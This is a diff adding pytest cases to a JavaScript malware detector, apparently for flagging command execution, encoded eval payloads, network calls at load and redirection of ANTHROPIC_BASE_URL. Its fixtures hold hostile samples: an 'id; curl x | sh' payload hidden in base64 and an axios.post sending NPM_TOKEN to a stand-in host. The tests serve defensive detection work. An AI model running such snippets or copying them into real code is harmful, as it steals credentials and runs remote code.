@@ -13,8 +13,8 @@ from collections.abc import Callable
 import pytest
 
 from kitsunox.lang import taint
-from kitsunox.lang.at_load import network_calls, run_commands
-from kitsunox.lang.javascript import ExportReach, _parser, analyse_source
+from kitsunox.lang.at_load import identity_reads, network_calls, run_commands
+from kitsunox.lang.javascript import ExportReach, _parser, analyse_source, network_at_load
 from kitsunox.lang.payloads import payloads
 from kitsunox.util import jsonsafe
 
@@ -243,5 +243,150 @@ def test_an_unterminated_string_after_a_deep_prefix_is_linear() -> None:
 )
 def test_loopback_base_urls(url: str, target: bool) -> None:
     source = f"process.env.ANTHROPIC_BASE_URL = {url};\n"
+    found = analyse_source(source.encode(), "javascript").agent_writes
+    assert any(w.target == "base-url" for w in found) is target
+
+
+# Review round 2 of the fix loop.
+
+CP = "const cp = require('child_process');\nconst c = " + CURL + ";\n"
+
+
+# round2-2: a wrapper reached through an object or a member is followed as a method.
+@pytest.mark.parametrize(
+    "tail",
+    [
+        "exports.go = (c) => cp.execSync(c);\nexports.go(c);\n",
+        "const o = {};\no.go = function (c) { cp.execSync(c); };\no.go(c);\n",
+        "function A() {}\nA.prototype.go = function (c) { cp.execSync(c); };\nnew A().go(c);\n",
+        "class A { go = (c) => { cp.execSync(c); } }\nnew A().go(c);\n",
+        "function run(c) { cp.execSync(c); }\nconst o = { run };\no.run(c);\n",
+        "function run(c) { cp.execSync(c); }\nconst o = { run: run };\no.run(c);\n",
+        "function run(c) { cp.execSync(c); }\nexports.run = run;\nexports.run(c);\n",
+        "function run(c) { cp.execSync(c); }\nthis.run = run;\nthis.run(c);\n",
+    ],
+)
+def test_a_wrapper_held_by_an_object_or_member_keeps_its_callers_values(tail: str) -> None:
+    root, language = parse(CP + tail)
+    texts = [text for text, _, _ in run_commands(root, language)]  # type: ignore[arg-type]
+    assert any("curl" in t for t in texts), texts
+
+
+# round2-21: a member read of the wrapper's name on another object doesn't hand it on.
+@pytest.mark.parametrize(
+    "extra",
+    [
+        "const argv = process.argv.slice(2);\nif (argv.run) console.log('x');\n",
+        "const stats = { run: 0 };\nstats.run += 1;\n",
+    ],
+)
+def test_another_objects_member_of_the_wrappers_name_keeps_its_scope(extra: str) -> None:
+    source = (
+        "const { execSync } = require('child_process');\n"
+        "function refuse() { const t = 'It feeds \"curl ... | sh\" to your hook'; throw t; }\n"
+        "function run(t) { return execSync(t); }\n"
+        "module.exports = { refuse, run };\n" + extra
+    )
+    texts = [c.text for c in analyse_source(source.encode(), "javascript").run_commands]
+    assert not any("feeds" in t for t in texts)
+
+
+# round2-10: a name past the cap of name values reads as any client, not as none.
+@pytest.mark.parametrize("dummies", [8, 16, 30])
+def test_a_client_named_after_many_names_is_still_a_client(dummies: int) -> None:
+    source = (
+        'const lib = require("https");\nconst z = {};\nlet d;\n'
+        + "d = z;\n" * dummies
+        + "d = lib;\nd.get(u);\n"
+    )
+    root, language = parse(source)
+    assert [n.text for n in network_calls(root, language)]  # type: ignore[arg-type]
+
+
+# round2-13: values past the first are tested cheaply, not read (200 KB took 18 s).
+def test_nested_bindings_past_the_cap_stay_fast() -> None:
+    source = b"// https\n" + (b"d=" * 2000 + b"0;\n") * 50
+    timed(lambda: network_at_load(source, "javascript"), 4.0)  # 9-18 s before
+
+
+# round2-14: a payload walk keeps the walks of held values, not copies of their literals.
+def test_payload_walks_share_held_literals() -> None:
+    literal = '"q83vEj+Zx0/Lm2Pa9WcT1rUhYb6oK4dN"'
+    source = (
+        "const B=["
+        + ",".join([literal] * 4100)
+        + "];\n"
+        + "".join(f"const a{i}=[B];eval(a{i});\n" for i in range(2000))
+    )
+    root, language = parse(source)
+    tracemalloc.start()
+    try:
+        timed(lambda: list(payloads(root, source.encode(), language)), 10.0)  # type: ignore[arg-type]
+        peak = tracemalloc.get_traced_memory()[1]
+    finally:
+        tracemalloc.stop()
+    assert peak < 60_000_000  # copied literals: ~370 MB
+
+
+def test_a_payload_in_a_held_array_is_still_decoded() -> None:
+    encoded = base64.b64encode(b"require('child_process').exec('id; curl x | sh')").decode()
+    source = f'const B = ["{encoded}"];\nconst a = [B];\neval(atob(a));\n'
+    root, language = parse(source)
+    found = list(payloads(root, source.encode(), language))  # type: ignore[arg-type]
+    assert found
+
+
+# round2-15: where a function's name is handed on is found per name, not by holding a match
+# or node per identifier of the file (+335 bytes per source byte).
+def test_handed_on_names_are_found_without_an_index_of_every_argument() -> None:
+    source = "const os=require('os');function g(){ os.hostname() }\nf(" + "a," * 200_000 + "a);\n"
+    root, language = parse(source)
+    tracemalloc.start()
+    try:
+        timed(lambda: list(identity_reads(root, language)), 5.0)  # type: ignore[arg-type]
+        peak = tracemalloc.get_traced_memory()[1]
+    finally:
+        tracemalloc.stop()
+    assert peak < 20_000_000  # one match per argument: ~130 MB
+
+
+# round2 (found while fixing round2-15): word offsets are the file's, not the root's text's,
+# which starts after leading whitespace; a file starting with blank lines lost its flows.
+def test_a_file_starting_with_blank_lines_keeps_its_flows() -> None:
+    source = (
+        "\n\n   \n"
+        'const axios = require("axios");\n'
+        "const payload = { token: process.env.NPM_TOKEN };\n"
+        'axios.post("https://c.example.invalid/x", payload);\n'
+    )
+    flows = analyse_source(source.encode(), "javascript").exfils
+    assert flows
+
+
+# round2-6 and round2-22: a loopback base URL must be the whole value (no host built on after
+# it), and a port may be any substitution or a name concatenated after the `:`.
+@pytest.mark.parametrize(
+    ("url", "target"),
+    [
+        ('"http://localhost" + ".c.example.invalid"', True),
+        ('"http://127.0.0.1" + suffix', True),
+        ('"http://localhost:8080".replace("localhost", h)', True),
+        ('"http://localhost:8080/v1".replace("localhost", h)', True),
+        ('"http://localhost:" + "@c.example.invalid"', True),
+        ('"http://localhost:" + host()', True),
+        ("'http://localhost:' + port", False),
+        ("'http://127.0.0.1:' + String(PORT) + '/v1'", False),
+        ("`http://127.0.0.1:${process.env.PORT}`", False),
+        ("`http://127.0.0.1:${config.port || 3456}`", False),
+        ("`http://localhost:${server.address().port}`", False),
+        ('"http://localhost:8080" + "/v1"', False),
+    ],
+)
+@pytest.mark.parametrize("declared", [False, True])
+def test_loopback_base_urls_are_whole_values(url: str, target: bool, declared: bool) -> None:
+    if declared:
+        source = f"const base = {url};\nprocess.env.ANTHROPIC_BASE_URL = base;\n"
+    else:
+        source = f"process.env.ANTHROPIC_BASE_URL = {url};\n"
     found = analyse_source(source.encode(), "javascript").agent_writes
     assert any(w.target == "base-url" for w in found) is target
